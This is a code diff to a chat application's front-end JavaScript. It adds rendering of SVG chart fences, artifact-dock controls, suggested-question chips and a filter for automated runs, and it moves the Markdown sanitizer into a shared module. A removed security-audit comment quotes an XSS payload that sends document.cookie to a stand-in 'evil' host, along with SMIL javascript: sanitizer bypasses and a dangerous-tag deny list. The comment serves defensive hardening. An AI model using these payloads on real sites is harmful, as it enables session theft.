@@ -334,82 +334,168 @@ window.addEventListener("pagehide", () => {
 // starts at 0; the bootstrap at the foot of this file ends it.
 _journeyStart("chat_load", { at: 0 });
 
-// --- Safe Markdown rendering (security audit F3) --------------------------
-// `marked` passes raw HTML straight through and ships no sanitizer, and the
-// dashboard CSP does not restrict inline event handlers, so `marked.parse(x)`
-// assigned to innerHTML is a stored-XSS sink: a chat message body like
-//   ![x](x) <img src=x onerror=fetch('//evil/'+document.cookie)>
-// authored by a co-presence peer executes in the victim's authenticated
-// session. Route EVERY marked.parse()->innerHTML through renderMarkdownSafe(),
-// which parses into an inert <template> (images don't fetch, handlers don't
-// fire there), strips dangerous elements/attributes + unsafe URL schemes, and
-// only then returns HTML for insertion. Never assign marked.parse() output to
-// innerHTML directly again.
-const _SAFE_URL_SCHEME_RE = /^(?:https?:|mailto:|tel:|#|\/|\.\/|\.\.\/|[^:]*$)/i;
-// SMIL animation elements defeat the two checks below by deferring them to
-// runtime: both operate on the attributes an element HAS, and SMIL sets an
-// attribute it does not have. Measured against this sanitizer, all three of
-// these survive it completely intact:
-//   <a href="#x"><animate attributeName="href" values="javascript:…"></a>
-//   <a><animate attributeName="xlink:href" to="javascript:…"></a>
-//   <set attributeName="onload" to="…">
-// The scheme allowlist never sees the first two — `values`/`to` are not
-// URL-bearing attribute NAMES — and the `on*` strip never sees the third,
-// because there the handler name is an attribute VALUE. `foreignObject` is
-// HTML-in-SVG; its `<script>` and `on*` payloads are removed today, but it is
-// the standard container in these chains and has no legitimate use in a chat
-// message. None of this is reachable by an honest chart: measured on real
-// matplotlib output, a figure contains zero SMIL elements and no
-// foreignObject, so blocking them costs the chart channel nothing.
+// ---------- SVG chart fences ----------------------------------------------
+// A chart reaches the reader as raw inline <svg> in the answer (see the
+// containment rule in chat.css). A model that has just written the SVG by
+// hand reads it as code, though, and fences it — ```svg — and a fence renders
+// as a code block: the reader got the chart's markup where the chart should
+// be. Observed on a live instance on both charts of one answer, with the
+// prompt's Charts section in force.
 //
-// This predates the chart work — <svg> was always allowed through — but that
-// work makes inline SVG a routine, actively-instructed output shape, and the
-// threat model is not matplotlib: a co-presence peer's message renders through
-// this same path (see the header note above), and no prompt rule binds them.
-const _DANGEROUS_TAGS = new Set([
-  "script", "iframe", "object", "embed", "link", "meta",
-  "style", "base", "form", "frame", "frameset", "template",
-  "animate", "animatetransform", "animatemotion", "set", "foreignobject",
-]);
+// So in an ANSWER (renderAnswerMarkdown — plans, tool results and quotes keep
+// the plain renderer) a fence whose body is one SVG document renders as that
+// document. marked emits it verbatim, exactly as it emits a raw inline <svg>,
+// and AgnesMarkdown.render's sanitizer (components/markdown_safe.js) walks it
+// afterwards: a fenced chart gets no trust an unfenced one does not have.
+// `xml` and `html` count too when the body is nothing but the document —
+// matplotlib's file opens with an XML prolog, which is what makes a model call
+// it xml. Anything else — a document still streaming in, markup with prose or
+// wrappers around it, another language — stays a code block.
+// ── svg fence helpers ──
+// tests/test_chat_answer_provenance_and_charts.py runs this block under node
+// with the vendored marked, so it may reach for `marked` but not the DOM.
+const _SVG_FENCE_LANGS = new Set(["svg", "xml", "html"]);
+// Every rule below mirrors the HTML parser, because that is what finally reads
+// the chart (renderMarkdownSafe parses into a <template>), not an XML parser:
+// where the two disagree — a `<?…` runs to its first `>` in HTML, a comment
+// also ends at `--!>` — the scan must see the document the browser will see.
+// A disagreement could only mis-shape a chart, never unsafe it: whatever this
+// accepts still goes through the sanitizer. Scanned by index, never by a
+// backtracking regex: this runs on every streaming tick, and the first
+// version's `(?:<!--[\s\S]*?-->\s*)*` took 17 ms at 22 comments and roughly
+// tripled with each two more.
+// A root start tag: `<svg` then whitespace, `/` or `>` — not `<svg-chart`.
+const _SVG_ROOT_RE = /^<svg[\s/>]/i;
+// An end tag for `svg` as HTML sees one: the name, then whitespace, `/` or
+// `>`. Only the XML spelling — optional whitespace, then `>` — ends a chart;
+// any other (junk or quoted attributes, `/>`, a bracket still streaming in)
+// ends the scan with no document, so every mistake lands on the "shows as
+// code" side. Sticky, so each try is anchored where the scan stands, and a
+// failed one costs only the whitespace it read: the scan stops right there,
+// never re-reads the rest of the fence for the next candidate.
+const _SVG_END_TAG_RE = /<\/svg[\s/>]/iy;
+const _SVG_CLOSE_RE = /<\/svg\s*>/iy;
+const _SVG_COMMENT_END_RE = /--!?>/g;
 
-function _sanitizeFragment(root) {
-  root.querySelectorAll("*").forEach((el) => {
-    if (_DANGEROUS_TAGS.has(el.tagName.toLowerCase())) {
-      el.remove();
-      return;
-    }
-    for (const attr of Array.from(el.attributes)) {
-      const name = attr.name.toLowerCase();
-      const value = attr.value || "";
-      // Drop all inline event handlers (onerror=, onload=, onclick=, …).
-      if (name.startsWith("on")) {
-        el.removeAttribute(attr.name);
-        continue;
-      }
-      // Constrain URL-bearing attributes to safe schemes; kill srcset entirely.
-      if (name === "href" || name === "src" || name === "xlink:href") {
-        if (!_SAFE_URL_SCHEME_RE.test(value.trim())) el.removeAttribute(attr.name);
-      } else if (name === "srcset") {
-        el.removeAttribute(attr.name);
-      } else if (name === "style" && /url\s*\(|expression|javascript:/i.test(value)) {
-        el.removeAttribute(attr.name);
-      }
-    }
-  });
-  return root;
+/** Whether `text` has the ASCII `prefix` at `at`, ignoring case. Compares a
+ *  prefix-sized slice, never a lowercased copy of the whole text: lowercasing
+ *  can change a string's length ("İ" becomes two code units), and indices
+ *  found in such a copy would not point into `text`. */
+function _svgHasAt(text, prefix, at) {
+  return text.slice(at, at + prefix.length).toLowerCase() === prefix;
 }
 
-function renderMarkdownSafe(text) {
-  const tpl = document.createElement("template");
-  // Parsing into a <template> is inert: no network fetches, no handler firing.
-  tpl.innerHTML = marked.parse(text || "");
-  _sanitizeFragment(tpl.content);
-  // AFTER the sanitizer on purpose: the icon pass builds its <svg><use>
-  // nodes itself from allowlisted names (see chat_icons.js), so it can add
-  // nothing the sanitizer would need to see — while running it earlier would
-  // let the sanitizer's attribute walk touch nodes this pass just vouched for.
-  applyInlineIcons(tpl.content);
-  return tpl.innerHTML;
+/** Where the HTML parser ends the comment, CDATA section, processing
+ *  instruction or other `<!…>` markup that opens at `lt`: the index just past
+ *  it, -1 when it is still open (streaming in, or never closed), or null when
+ *  none opens there. None of them can close the root. */
+function _svgSkipMarkup(text, lt) {
+  if (text.startsWith("<!--", lt)) {
+    const body = lt + 4;
+    if (text.startsWith(">", body)) return body + 1; // <!-->
+    if (text.startsWith("->", body)) return body + 2; // <!--->
+    _SVG_COMMENT_END_RE.lastIndex = body;
+    const end = _SVG_COMMENT_END_RE.exec(text);
+    return end ? end.index + end[0].length : -1;
+  }
+  // CDATA is case-sensitive; any other `<!…` — and every `<?…` — is a bogus
+  // comment to HTML, ended by its first `>`.
+  if (text.startsWith("<![CDATA[", lt)) {
+    const end = text.indexOf("]]>", lt + 9);
+    return end < 0 ? -1 : end + 3;
+  }
+  if (text.startsWith("<!", lt) || text.startsWith("<?", lt)) {
+    const end = text.indexOf(">", lt + 2);
+    return end < 0 ? -1 : end + 1;
+  }
+  return null;
+}
+
+/** Index just past the first </svg> in `text` at or after `from` that is not
+ *  inside skipped markup, or -1 — also when that first end tag is not spelt
+ *  `</svg>` / `</svg >`. One pass over the `<`s. */
+function _svgEndTagEnd(text, from) {
+  let at = from;
+  for (;;) {
+    const lt = text.indexOf("<", at);
+    if (lt < 0) return -1;
+    const skipped = _svgSkipMarkup(text, lt);
+    if (skipped === -1) return -1;
+    if (skipped !== null) {
+      at = skipped;
+      continue;
+    }
+    _SVG_END_TAG_RE.lastIndex = lt;
+    if (_SVG_END_TAG_RE.test(text)) {
+      _SVG_CLOSE_RE.lastIndex = lt;
+      return _SVG_CLOSE_RE.test(text) ? _SVG_CLOSE_RE.lastIndex : -1;
+    }
+    at = lt + 1;
+  }
+}
+
+/** The SVG document a fenced code block holds, or null when it holds anything
+ *  else. `infostring` is the fence's info string (`svg`, `xml title=…`). */
+function svgFenceDocument(infostring, body) {
+  const lang = String(infostring || "").trim().split(/\s+/)[0].toLowerCase();
+  if (!_SVG_FENCE_LANGS.has(lang)) return null;
+  const text = String(body || "").trim();
+  // Ahead of the root: whatever markup matplotlib writes there — an XML
+  // declaration, a doctype, comments — and nothing else.
+  let at = 0;
+  for (;;) {
+    while (at < text.length && /\s/.test(text[at])) at++;
+    const skipped = _svgSkipMarkup(text, at);
+    if (skipped === null) break;
+    if (skipped === -1) return null;
+    at = skipped;
+  }
+  if (!_SVG_ROOT_RE.test(text.slice(at, at + 5))) return null;
+  // ONE document: its root's </svg> is the first in the fence outside
+  // skipped markup, and the last thing in it. A second document, prose
+  // between two, or a nested <svg> closes one earlier and stays code; one
+  // still streaming in has none yet.
+  return _svgEndTagEnd(text, at) === text.length ? text.slice(at) : null;
+}
+
+let _answerParseOptions = null;
+/** `marked.parse` options that render an SVG fence as its picture. Per call,
+ *  not `marked.use`: every other renderMarkdownSafe caller keeps showing a
+ *  fence as code. Built on first use rather than at module evaluation, so it
+ *  never depends on when the vendored marked script ran. */
+function answerParseOptions() {
+  if (_answerParseOptions) return _answerParseOptions;
+  const renderer = new marked.Renderer();
+  const renderCode = renderer.code.bind(renderer);
+  renderer.code = (body, infostring, escaped) => {
+    const svg = svgFenceDocument(infostring, body);
+    return svg === null ? renderCode(body, infostring, escaped) : svg + "\n";
+  };
+  _answerParseOptions = { renderer };
+  return _answerParseOptions;
+}
+// ── end svg fence helpers ──
+
+// --- Safe Markdown rendering (security audit F3) --------------------------
+// `marked.parse(x)` assigned to innerHTML is a stored-XSS sink (a co-presence
+// peer's message renders here too). The sanitizer lives in ONE place,
+// components/markdown_safe.js (`AgnesMarkdown.render`), shared with the
+// builder pages; route EVERY marked.parse()->innerHTML through
+// renderMarkdownSafe(). Never assign marked.parse() output to innerHTML
+// directly, and never grow a second sanitizer here.
+function renderMarkdownSafe(text, parseOptions) {
+  // The icon pass runs AFTER the sanitizer on purpose (see markdown_safe.js):
+  // it builds its <svg><use> nodes itself from allowlisted names, see
+  // chat_icons.js.
+  return window.AgnesMarkdown.render(text, _markdownDecorator(), parseOptions);
+}
+
+function _markdownDecorator() {
+  if (!window.ArtifactDock || !_isArtifactConversation()) return applyInlineIcons;
+  return (fragment) => {
+    window.ArtifactDock.neutraliseRemoteImages(fragment, window.location.origin);
+    applyInlineIcons(fragment);
+  };
 }
 
 let ws = null;
@@ -680,6 +766,14 @@ function _maybeOpenInitialSession() {
   });
 }
 
+/** Whether the open conversation is about an artifact (`artifact-discuss` /
+ *  `artifact-companion`) — the session row projects `artifact_chat` for those
+ *  profiles only. */
+function _isArtifactConversation() {
+  const meta = currentChatId ? _sessionsCache.find(s => s.id === currentChatId) : null;
+  return Boolean(meta && meta.artifact_chat);
+}
+
 /** Re-read the open conversation's title/agent from the sidebar cache.
  *
  *  The early deep-link restore runs BEFORE `loadSidebar()` resolves, so it has
@@ -690,12 +784,20 @@ function _resyncOpenSessionMeta() {
   if (!currentChatId) return;
   const meta = _sessionsCache.find(s => s.id === currentChatId);
   if (!meta) return;
-  // The early deep-link restore had no row to read the subject from either.
+  // The early deep-link restore had no row to read the subject from either
+  // — nor the Editor's suggested questions (issue #2983) an empty Discuss
+  // conversation offers as chips under it; both come from this same row.
   _syncSubjectLine(meta.subject);
-  if (meta.agent_id && !_currentAgentId) {
-    _currentAgentId = meta.agent_id;
-    _syncAgentIdentity();
-  }
+  _syncArtifactStarterChips(meta);
+  if (meta.agent_id && !_currentAgentId) _currentAgentId = meta.agent_id;
+  // Always: the header's agent badge reads this row, which an early deep-link
+  // restore did not have yet — so a plain-chat conversation, or one whose
+  // agent id was already known, kept an empty badge until the next open.
+  _syncAgentIdentity();
+  // …and the composer's invitation, which reads the same row: a scheduled
+  // run's conversation opened from a link says "Reply to …", not the
+  // new-chat prompt the early restore fell back to (Devin Review on #3066).
+  if (_sessionHasTurns) _syncComposerForRun(meta);
   if (meta.title && _sessionHasTurns) setThreadTitle(meta.title);
 }
 
@@ -1262,6 +1364,7 @@ const SUBJECT_TITLE_MAX = 120;
  *  The title is untrusted author text: textContent only, never innerHTML.
  *  The link takes only an http(s) URL, set via `href`. */
 function _syncSubjectLine(subject) {
+  _syncArtifactDock(subject);
   const line = $("chat-subject");
   const link = $("chat-subject-link");
   const version = $("chat-subject-version");
@@ -1270,6 +1373,11 @@ function _syncSubjectLine(subject) {
   _syncFoldCommentNote();
   if (!subject || subject.kind !== "artifact" || typeof subject.title !== "string") {
     line.hidden = true;
+    // No subject, no starter chips (issue #2983): every reset path — a
+    // failed create, an inaccessible restore, an archive — comes through
+    // here with `null`, and a chip left behind would prefill an artifact
+    // question into a conversation that is no longer about it.
+    _syncArtifactStarterChips(null);
     return;
   }
   let title = subject.title.trim() || "Untitled artifact";
@@ -1345,13 +1453,18 @@ function _artifactRow(item) {
     badge.textContent = text;
     row.appendChild(badge);
   }
+  const dockBtn = _showBesideChatButton(item, "cloud-chat-artifact-dock-btn");
+  if (dockBtn) row.appendChild(dockBtn);
   return row;
 }
+
+let _lastArtifactsStrip = null;
 
 /** Draw (or hide) the strip. `items` is the server's list — `null`/empty
  *  hides it, which is also how a conversation that never touched an
  *  artifact, or a freshly opened one, looks. */
 function _syncArtifactsStrip(items) {
+  _lastArtifactsStrip = items;
   const strip = $("chat-artifacts");
   const list = $("chat-artifacts-list");
   const more = $("chat-artifacts-more");
@@ -1397,8 +1510,346 @@ function _artifactsFromHistory(history) {
 }
 // ---------- end artifacts strip ------------------------------------------
 
-//: The first question a Discuss conversation is pre-filled with.
+const _artifactReaderOrigin = document.body ? document.body.dataset.artifactReaderOrigin || "" : "";
+const _artifactDock = window.ArtifactDock && window.ArtifactSelectionPanel && $("chat-artifact-dock")
+  ? window.ArtifactDock.create({
+      frame: $("chat-artifact-dock-frame"),
+      status: $("chat-artifact-dock-status"),
+      title: $("chat-artifact-dock-title"),
+      modeBox: $("chat-artifact-dock-mode"),
+      chip: {
+        box: $("chat-artifact-selection"),
+        label: $("chat-artifact-selection-label"),
+        text: $("chat-artifact-selection-text"),
+        more: $("chat-artifact-selection-more"),
+        full: $("chat-artifact-selection-full"),
+        images: $("chat-artifact-selection-images"),
+        clear: $("chat-artifact-selection-clear"),
+      },
+      readerOrigin: _artifactReaderOrigin,
+      brand: _brandName(),
+    })
+  : null;
+let _dockChatId = null;
+let _dockDismissed = false;
+
+function _boundDiscussMeta() {
+  const meta = currentChatId ? _sessionsCache.find(s => s.id === currentChatId) : null;
+  if (!meta || !meta.artifact_chat || meta.artifact_chat.bound !== true) return null;
+  if (meta.profile_context && meta.profile_context.version !== undefined) return null;
+  return meta;
+}
+
+function _artifactDockAvailable() {
+  return !!(_artifactDock && _artifactReaderOrigin && _boundDiscussMeta());
+}
+
+function _setArtifactDockOpen(open) {
+  const aside = $("chat-artifact-dock");
+  if (!aside) return;
+  aside.hidden = !open;
+  document.body.classList.toggle("chat-artifact-dock-open", !!open);
+  const reopen = $("chat-subject-dock");
+  if (reopen) reopen.hidden = open || !_artifactDockAvailable();
+}
+
+function _showBesideChat(item) {
+  if (!_artifactDockAvailable()) return;
+  const target = window.ArtifactDock.targetFrom(item);
+  if (!target) {
+    showToast("This artifact cannot be shown beside the chat.", "warn");
+    return;
+  }
+  _dockDismissed = false;
+  _setArtifactDockOpen(true);
+  _artifactDock.show(target);
+}
+
+function _syncNewArtifactConversationButton(subject) {
+  const btn = $("chat-subject-new");
+  if (!btn) return;
+  btn.hidden = !(subject && subject.kind === "artifact" && _boundDiscussMeta() && window.ArtifactDock
+    && window.ArtifactDock.targetFrom(subject));
+}
+
+function _legacyCompanionMeta() {
+  const meta = currentChatId ? _sessionsCache.find(s => s.id === currentChatId) : null;
+  if (!meta || !meta.artifact_chat || meta.artifact_chat.bound !== true) return null;
+  return meta.profile_context && meta.profile_context.version !== undefined ? meta : null;
+}
+
+function _syncLegacyCompanionButton() {
+  const legacy = !_legacyCompanionMeta();
+  const btn = $("chat-subject-legacy");
+  if (btn) btn.hidden = legacy;
+  const line = $("chat-legacy-companion");
+  if (line) line.hidden = legacy;
+}
+
+function _errorCode(err) {
+  if (!err) return "";
+  if (err.code) return String(err.code);
+  const d = err.detail;
+  return d && typeof d === "object" && typeof d.error === "string" ? d.error : "";
+}
+
+function _continueLegacyCompanionInNewChat() {
+  const meta = _legacyCompanionMeta();
+  const btn = $("chat-subject-legacy");
+  if (!meta || (btn && btn.disabled)) return;
+  if (btn) btn.disabled = true;
+  api(`/api/chat/sessions/${encodeURIComponent(meta.id)}/open-in-full-chat`, { method: "POST" })
+    .then((res) => {
+      const url = res && typeof res.url === "string" ? res.url : "";
+      if (url.indexOf("/chat?session=") !== 0) throw new Error("open_in_full_chat_failed");
+      window.location.href = url;
+    })
+    .catch((err) => {
+      if (btn) btn.disabled = false;
+      if (handleExpiredSession(err)) return;
+      const busy = _errorCode(err) === "companion_busy";
+      showToast(
+        busy
+          ? "An answer is still being written. Try again once it has finished."
+          : "This conversation could not be continued in a new chat.",
+        "error",
+      );
+    });
+}
+
+let _newBoundConversationPending = null;
+
+function _startNewBoundArtifactConversation() {
+  if (_newBoundConversationPending) return _newBoundConversationPending;
+  const meta = _boundDiscussMeta();
+  const target = meta && meta.subject && window.ArtifactDock ? window.ArtifactDock.targetFrom(meta.subject) : null;
+  if (!target) return null;
+  const btn = $("chat-subject-new");
+  if (btn) btn.disabled = true;
+  _newBoundConversationPending = Promise.resolve()
+    .then(() => newChat(null, target.ref, { ask: true }))
+    .catch((err) => {
+      if (!handleExpiredSession(err)) showToast(_artifactStartMessage(err), "error");
+    })
+    .finally(() => {
+      _newBoundConversationPending = null;
+      if (btn) btn.disabled = false;
+    });
+  return _newBoundConversationPending;
+}
+
+function _syncArtifactDock(subject) {
+  _syncNewArtifactConversationButton(subject);
+  _syncLegacyCompanionButton();
+  if (!_artifactDock) return;
+  const bound = _artifactDockAvailable() && subject && subject.kind === "artifact";
+  if (!bound && !subject && _artifactDockAvailable() && _dockChatId === currentChatId) {
+    _setArtifactDockOpen(!_dockDismissed);
+    return;
+  }
+  if (!bound) {
+    if (_dockChatId !== null || !$("chat-artifact-dock").hidden) {
+      _dockChatId = null;
+      _dockDismissed = false;
+      _artifactDock.hide();
+      _setArtifactDockOpen(false);
+    }
+    return;
+  }
+  if (_dockChatId === currentChatId) {
+    _setArtifactDockOpen(!_dockDismissed);
+    return;
+  }
+  _dockChatId = currentChatId;
+  _dockDismissed = false;
+  const target = window.ArtifactDock.targetFrom(subject);
+  _setArtifactDockOpen(true);
+  _artifactDock.show(target);
+  _syncArtifactsStrip(_lastArtifactsStrip);
+}
+
+function _showBesideChatButton(item, cls) {
+  if (!_artifactDockAvailable() || !window.ArtifactDock.targetFrom(item)) return null;
+  const btn = document.createElement("button");
+  btn.type = "button";
+  btn.className = cls;
+  btn.textContent = "Show beside chat";
+  btn.addEventListener("click", () => _showBesideChat(item));
+  return btn;
+}
+
+function _takeDockSelection() {
+  if (!_artifactDock || !_boundDiscussMeta()) return null;
+  return _artifactDock.take();
+}
+
+function _restoreDockSelection(entry) {
+  if (!_artifactDock || !entry) return false;
+  return _artifactDock.restore(entry);
+}
+
+function _canRestoreDockSelection(entry) {
+  return !!(_artifactDock && entry && _artifactDock.canRestore(entry));
+}
+
+function _renderArtifactChatClosed(reason) {
+  const meta = _boundDiscussMeta();
+  const subject = meta && meta.subject;
+  const target = subject ? window.ArtifactDock.targetFrom(subject) : null;
+  if (_artifactDock) _artifactDock.clear();
+  renderSystemNote(window.ArtifactDock.refusalCopy(reason, subject && subject.title), "error", {
+    action: {
+      label: "Start a new conversation",
+      onClick: () => {
+        const start = target ? newChat(null, target.ref, { ask: true }) : newChat();
+        Promise.resolve(start).catch((err) => {
+          if (!handleExpiredSession(err)) showToast(_artifactStartMessage(err), "error");
+        });
+      },
+    },
+  });
+}
+
+async function _adoptOrCreateBoundArtifactChat(ref, { fresh = false, version = null } = {}) {
+  let rows = [];
+  if (!fresh) {
+    try {
+      rows = await api(`/api/chat/sessions?profile=artifact-discuss&subject=${encodeURIComponent(ref)}`);
+    } catch (err) {
+      if (err && err.status === 401) throw err;
+      rows = [];
+    }
+  }
+  const row = Array.isArray(rows) ? rows.find(r => r && r.id && r.artifact_chat && r.artifact_chat.bound === true) : null;
+  let result;
+  if (row && !row.artifact_chat.refused) {
+    if (!_sessionsCache.some(s => s.id === row.id)) _sessionsCache.unshift(row);
+    await openSession(row.id);
+    result = { sessionId: row.id, created: false };
+  } else {
+    let sessionId;
+    try {
+      sessionId = await newChat(null, ref, { ask: true });
+    } catch (err) {
+      if (!err || err.status !== 501) throw err;
+      return { sessionId: await newChat(null, ref), created: true };
+    }
+    result = { sessionId, created: true };
+  }
+  _dockRequestedVersion(version, result.sessionId);
+  return result;
+}
+
+function _dockRequestedVersion(version, sessionId) {
+  if (!Number.isInteger(version) || version < 1) return;
+  if (!sessionId || currentChatId !== sessionId) return;
+  const meta = _boundDiscussMeta();
+  if (!meta || !meta.subject || meta.subject.kind !== "artifact") return;
+  _showBesideChat(Object.assign({}, meta.subject, { version }));
+}
+
+{
+  const newBtn = $("chat-subject-new");
+  if (newBtn) newBtn.addEventListener("click", _startNewBoundArtifactConversation);
+  const legacyBtn = $("chat-subject-legacy");
+  if (legacyBtn) legacyBtn.addEventListener("click", _continueLegacyCompanionInNewChat);
+}
+
+if (_artifactDock) {
+  const closeBtn = $("chat-artifact-dock-close");
+  if (closeBtn) {
+    closeBtn.addEventListener("click", () => {
+      _dockDismissed = true;
+      _artifactDock.clear();
+      _setArtifactDockOpen(false);
+    });
+  }
+  const reopen = $("chat-subject-dock");
+  if (reopen) {
+    reopen.addEventListener("click", () => {
+      const meta = _boundDiscussMeta();
+      const current = _artifactDock.target();
+      if (current) {
+        _dockDismissed = false;
+        _setArtifactDockOpen(true);
+      } else if (meta && meta.subject) {
+        _showBesideChat(meta.subject);
+      }
+    });
+  }
+}
+
+//: The first question a Discuss conversation is pre-filled with — when the
+//: artifact's Editor wrote no suggested questions of their own.
 const ARTIFACT_STARTER_PROMPT = "Summarize this artifact and its key numbers.";
+//: The composer's input generation (`_composerInputGen`, declared with the
+//: composer state below) the generic starter was inserted at, null when it was not
+//: (or was already replaced). Chips arriving later replace the starter only
+//: while this still equals `_composerInputGen`.
+let _starterPrefillGen = null;
+
+/** Whether the open conversation's cached row already says the Editor wrote
+ *  suggested questions — in which case the chips are on their way with the
+ *  history fetch and the generic starter must not be inserted at all. */
+function _sessionCarriesSuggestedQuestions() {
+  const meta = _sessionsCache.find(s => s.id === currentChatId);
+  const questions = meta && meta.subject && meta.subject.kind === "artifact" ? meta.subject.suggested_questions : null;
+  return Array.isArray(questions) && questions.length > 0;
+}
+
+/** The Editor's suggested questions (issue #2983) as chips under the
+ *  "Discussing" line, from the session's `subject.suggested_questions`,
+ *  for a conversation that has not started. "Started" is `_sessionHasTurns`
+ *  — what the history fetch proved — never the title: a session can be
+ *  renamed while it is still empty (rename_session), and a renamed empty
+ *  discussion keeps its chips. Rendered by the shared
+ *  js/suggested_questions.js component (textContent only — author text).
+ *  A click PREFILLS the composer (`fillComposer`: the reader sees and edits
+ *  the question before it costs a turn, and presses Send) — never sends.
+ *  The chips stay, so another can be picked, until the conversation has a
+ *  turn (`_markConversationStarted`) or the subject is reset
+ *  (`_syncSubjectLine(null)` — a failed create, an inaccessible restore, a
+ *  session archived or switched), so a click can never put an artifact
+ *  question into a context-less chat. Returns how many chips are showing,
+ *  0 when none. */
+function _syncArtifactStarterChips(meta) {
+  const box = $("chat-artifact-questions");
+  const chips = window.suggestedQuestionChips;
+  if (!box || !chips) return 0;
+  const subject = meta && meta.subject;
+  const questions = subject && subject.kind === "artifact" ? subject.suggested_questions : null;
+  // Only once THIS conversation's history has loaded and shown no turns:
+  // the sidebar can resolve before the history fetch, and `_sessionHasTurns`
+  // is false until that fetch says otherwise, so an earlier draw would show
+  // chips for a conversation that turns out to have messages.
+  if (!Array.isArray(questions) || !questions.length || _sessionHasTurns || _historyLoadedFor !== currentChatId) {
+    chips.clear(box);
+    return 0;
+  }
+  const n = chips.render(box, questions, (text) => {
+    fillComposer(text);
+    // Not a dashboard suggestion chip: a seed one of those left behind must
+    // not be recorded as accepted when this question is sent.
+    _composerSeed = null;
+  });
+  // The chips replace the generic starter: `newChat` resolves after the
+  // sidebar fetch, not after the history fetch that draws these, so on a
+  // slow history the deep link may already have put the fixed first question
+  // in the composer. Cleared only while it is exactly that text and the
+  // reader has not typed since it went in — an edit is theirs to keep.
+  const ta = $("chat-input");
+  if (n && ta && ta.value === ARTIFACT_STARTER_PROMPT && _starterPrefillGen !== null && _starterPrefillGen === _composerInputGen) {
+    _setComposerText(ta, "");
+    autosizeComposer();
+  }
+  _starterPrefillGen = null;
+  return n;
+}
+
+function _artifactStarterChipsShown() {
+  const box = $("chat-artifact-questions");
+  return !!box && !box.hidden;
+}
 
 /** Pre-fill — never send — the composer of the conversation `sessionId`
  *  opened by `/chat?artifact=`, and focus it. A GET never sends a message on
@@ -1434,7 +1885,14 @@ function _prefillArtifactStarter(artifactRef, commentId, sessionId, inputGenAtSt
   if (Number.isInteger(inputGenAtStart) && _composerInputGen !== inputGenAtStart) return;
   const ta = $("chat-input");
   if (!ta || ta.value.trim()) return;
+  // The Editor's suggested questions (issue #2983) stand in for the generic
+  // starter: none is inserted when their chips are showing or the created
+  // row already carries questions (the chips come with the history fetch,
+  // which may be after `newChat` resolved). A fold request is the person's
+  // explicit ask and is pre-filled regardless — the chips then leave it be.
+  if (!commentId && (_artifactStarterChipsShown() || _sessionCarriesSuggestedQuestions())) return;
   _setComposerText(ta, ARTIFACT_STARTER_PROMPT);
+  _starterPrefillGen = commentId ? null : _composerInputGen;
   autosizeComposer();
   ta.focus();
   if (!commentId) return;
@@ -1505,8 +1963,8 @@ function _syncFoldCommentNote() {
 //
 // 1. It must NOT go through renderMarkdownSafe. Mermaid's output carries a
 //    <style> block that every one of its class-based colours depends on, and
-//    `style` is in _DANGEROUS_TAGS — sanitizing mermaid's SVG would strip its
-//    appearance and leave a grey skeleton. So the fence survives sanitization
+//    `style` is in _DANGEROUS_TAGS (markdown_safe.js) — sanitizing mermaid's
+//    SVG would strip its appearance and leave a grey skeleton. So the fence survives sanitization
 //    as an ordinary code block (inert text), and only afterwards do we hand
 //    the SOURCE to mermaid and insert what it returns. The untrusted thing is
 //    the diagram source; `securityLevel: 'strict'` is mermaid's own answer to
@@ -2968,10 +3426,11 @@ function _clearNextActions() {
 }
 
 /** The one way answer markdown reaches the DOM: both wire-format trailers
- *  removed, then sanitized. Streaming and both final render paths go through
- *  here so a fence can never reach the screen from one path and not another. */
+ *  removed, SVG fences drawn as charts, then sanitized. Streaming and both
+ *  final render paths go through here so a fence can never reach the screen
+ *  from one path and not another. */
 function renderAnswerMarkdown(content) {
-  return renderMarkdownSafe(stripNextActionsFence(stripSourcesFence(content)));
+  return renderMarkdownSafe(stripNextActionsFence(stripSourcesFence(content)), answerParseOptions());
 }
 
 /** The answer text `renderAnswerMarkdown` actually paints: the same two
@@ -3261,6 +3720,30 @@ let _sessionsCache = [];
  *  Topnav is unaffected — its conversations column is full-height and uncapped. */
 const RAIL_RECENT_LIMIT = 5;
 
+/** A conversation the caller never started: a scheduled run, or one agent
+ *  delegating a sub-request to another. Both create a REAL session owned by
+ *  the caller, which is why they have always appeared in this list,
+ *  indistinguishable from work someone actually did.
+ *
+ *  Read off `unattended`, which the server derives from the RUN'S OWN TRIGGER.
+ *  It used to be `surface === "api"`, and that was wrong: `agnes chat <slug>`
+ *  opens an API-surface session too, so a conversation someone was actively
+ *  typing in their terminal was labelled "Automated" and dropped out of their
+ *  own sidebar.
+ *
+ *  They are kept out of the RECENT feed and nowhere else. The feed is five
+ *  rows whose job is "put me back into what I was doing", and one agent on a
+ *  daily schedule produces thirty conversations a month — enough to push a
+ *  person's own work off the bottom of it within a week. They stay on /chats
+ *  (which has a filter and a search box) and keep their pin if they have one:
+ *  pinning is an explicit "keep this in front of me" and outranks this rule.
+ *
+ *  The OPEN conversation is exempt too (see below) — being inside a
+ *  conversation that is missing from the list beside it reads as a bug. */
+function _isBackgroundRun(s) {
+  return s && s.unattended && s.id !== currentChatId;
+}
+
 /** Whether a conversation earns a row in the history list: only once it has a
  *  persisted message. A session row exists the moment "+ New chat" is
  *  clicked, long before anything is said in it — and drawing that row is what
@@ -3314,7 +3797,7 @@ async function loadSidebar() {
     // recent work, and the rest lives on /chats behind the rail's Chats row.
     // See RAIL_RECENT_LIMIT for why a cap is right here and was wrong before
     // that page existed. Pins are above and uncapped.
-    const recent = shown.filter(s => !s.pinned).slice(0, RAIL_RECENT_LIMIT);
+    const recent = shown.filter(s => !s.pinned && !_isBackgroundRun(s)).slice(0, RAIL_RECENT_LIMIT);
     for (const s of recent) ul.appendChild(_makeSidebarItem(s));
   } else {
     // TOPNAV — the full-height conversations column, unchanged: five date
@@ -3387,10 +3870,13 @@ function _makeSidebarItem(s) {
     li.dataset.pinned = "1";
     li.classList.add("is-pinned");
   }
-  li.title = s.title || `Untitled · ${s.id}`;
+  // Both carry the agent too: the mark below is `aria-hidden`, so this is
+  // where a monogram becomes a name — on hover, and for a screen reader.
+  const describe = (window.agentMark && window.agentMark.describe) || ((_s, t) => t);
+  li.title = describe(s, s.title || `Untitled · ${s.id}`);
   li.setAttribute("role", "button");
   li.tabIndex = 0;
-  li.setAttribute("aria-label", `Open ${s.title || "untitled conversation"}`);
+  li.setAttribute("aria-label", `Open ${describe(s, s.title || "untitled conversation")}`);
   // The journey starts on the gesture and is claimed by the open it makes
   // (`_journeyClaimOpen`), which is what tells it apart from any other open.
   li.onclick = () => { _journeyStart("chat_open"); openSession(s.id); };
